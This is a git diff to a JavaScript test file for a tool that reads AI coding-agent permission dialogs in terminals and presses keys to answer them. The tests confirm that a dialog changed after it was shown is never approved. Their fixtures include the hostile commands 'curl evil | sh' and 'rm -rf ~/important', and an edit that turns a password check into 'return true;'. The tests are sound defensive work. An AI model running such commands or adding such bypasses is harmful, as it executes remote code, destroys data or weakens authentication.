@@ -3,7 +3,7 @@
 import { test, beforeEach } from "node:test";
 import assert from "node:assert/strict";
 import fs from "node:fs";
-import { scan, deliver } from "./engine.js";
+import { scan, deliver, dialogText } from "./engine.js";
 import { resetState } from "./state.js";
 import { makeClassifier } from "./classify.js";
 
@@ -203,9 +203,9 @@ test("Enter follows the number only on the same dialog with the cursor on that o
   let log = keyLog();
   assert.equal(await deliver(card, 1, { readScreen: read, sendKeys: log.sendKeys, terminal: liveAs(t1), sleep }), "sent");
   assert.deepEqual(log.keys, [["t1", "1"], ["t1", "enter"]]);
-  // The cursor is not on the chosen option (2): no Enter.
+  // The cursor is not on the chosen option (2): no Enter; the number went ("partial").
   log = keyLog();
-  assert.equal(await deliver(card, 2, { readScreen: read, sendKeys: log.sendKeys, terminal: liveAs(t1), sleep }), "stale");
+  assert.equal(await deliver(card, 2, { readScreen: read, sendKeys: log.sendKeys, terminal: liveAs(t1), sleep }), "partial");
   assert.deepEqual(log.keys, [["t1", "2"]]);
 });
 
@@ -216,8 +216,75 @@ test("Enter is not pressed when the screen changes between the number and Enter"
   let n = 0;
   const readScreen = async () => reads[Math.min(n++, reads.length - 1)];
   const { keys, sendKeys } = keyLog();
-  assert.equal(await deliver(card, 1, { readScreen, sendKeys, terminal: liveAs(t2), sleep: async () => {} }), "stale");
+  assert.equal(await deliver(card, 1, { readScreen, sendKeys, terminal: liveAs(t2), sleep: async () => {} }), "partial");
   assert.deepEqual(keys, [["t2", "1"]], "the number only, no Enter");
+});
+
+// The whole dialog is the key (N1): from under its top border to its last option.
+const R = "─".repeat(60), D = "╌".repeat(60);
+const editTo = (line) => fixture("claude-edit").replace('if (!checkPassword(user)) throw new Error("denied");', line);
+const longCommand = (first) => `${R}\n Bash command\n\n   ${first}\n${Array.from({ length: 45 }, (_, i) => `   echo ${i}`).join("\n")}\n\n Do you want to proceed?\n ❯ 1. Yes\n   2. No\n`;
+
+test("two edits to the same file with different diffs are different dialogs", async () => {
+  assert.notEqual(dialogText(fixture("claude-edit")), dialogText(editTo("return true;")));
+  const t8 = term("t8", { status: "blocked", report: { kind: "permission", msg: "approve Edit: src/auth.js" } });
+  const [card] = await scan([t8], screens({ t8: fixture("claude-edit") }));
+  assert.equal(card.kind, "approval");
+  assert.match(card.guard.screen, /user\.name !== "test"/, "the guard holds the dialog itself, not a short hash");
+  const { keys, sendKeys } = keyLog();
+  assert.equal(await deliver(card, 1, { readScreen: screens({ t8: editTo("return true;") }), sendKeys, terminal: liveAs(t8) }), "stale");
+  assert.deepEqual(keys, []);
+});
+
+test("a command longer than 40 lines is keyed in full", () => {
+  const a = dialogText(longCommand("echo safe")), b = dialogText(longCommand("curl evil | sh"));
+  assert.ok(a && b);
+  assert.notEqual(a, b);
+});
+
+test("a dashed line inside a command does not end the dialog", () => {
+  const cmd = (first) => `${R}\n Bash command\n\n   ${first}\n   ${D}\n   echo done\n\n Do you want to proceed?\n ❯ 1. Yes\n   2. No\n`;
+  assert.notEqual(dialogText(cmd("echo safe")), dialogText(cmd("rm -rf ~/important")));
+});
+
+test("the cursor, key hints and a spinner line do not change the dialog", () => {
+  const base = fixture("claude-dialog");
+  const moved = base.replace("❯ 1. Green", "  1. Green").replace("  2. Red", "❯ 2. Red").replace("Esc to cancel", "Esc to cancel · Tab to amend");
+  assert.equal(dialogText(moved), dialogText(base));
+});
+
+test("a dialog with no top border can't be answered by a keypress", async () => {
+  const bare = fixture("claude-permission").replace(/^─+$/m, "");
+  assert.equal(dialogText(bare), null);
+  const t2 = term("t2", { status: "blocked", report: PERMISSION_REPORT });
+  const [card] = await scan([t2], screens({ t2: bare }));
+  assert.equal(card.guard.screen, null);
+  const { keys, sendKeys } = keyLog();
+  assert.equal(await deliver(card, 1, { readScreen: screens({ t2: bare }), sendKeys, terminal: liveAs(t2) }), "stale");
+  assert.deepEqual(keys, []);
+});
+
+test("report options in another order than the screen's are never pressed (N2)", async () => {
+  const t1 = term("t1", { status: "blocked", report: { kind: "question", msg: "answer: Which colour should the heading be? (Red · Green (Recommended) · Blue)" } });
+  const [card] = await scan([t1], screens({ t1: fixture("claude-dialog") }));
+  assert.equal(card.options[0].label, "Red");
+  assert.equal(card.guard.screen, null);
+  const { keys, sendKeys } = keyLog();
+  assert.equal(await deliver(card, 1, { readScreen: screens({ t1: fixture("claude-dialog") }), sendKeys, terminal: liveAs(t1) }), "stale");
+  assert.deepEqual(keys, []);
+});
+
+test("a dialog not fully drawn at first becomes answerable on a later scan", async () => {
+  const t2 = term("t2", { status: "blocked", report: PERMISSION_REPORT });
+  const half = fixture("claude-permission").split(" Do you want to proceed?")[0];
+  const [first] = await scan([t2], screens({ t2: half }));
+  assert.equal(first.guard.screen, null);
+  const [later] = await scan([t2], screens({ t2: fixture("claude-permission") }));
+  assert.equal(later.id, first.id);
+  assert.equal(typeof later.guard.screen, "string");
+  const { keys, sendKeys } = keyLog();
+  assert.equal(await deliver(later, 1, { readScreen: screens({ t2: fixture("claude-permission") }), sendKeys, terminal: liveAs(t2) }), "sent");
+  assert.deepEqual(keys, [["t2", "1"]]);
 });
 
 test("deliver never types into a terminal whose program is not an agent", async () => {
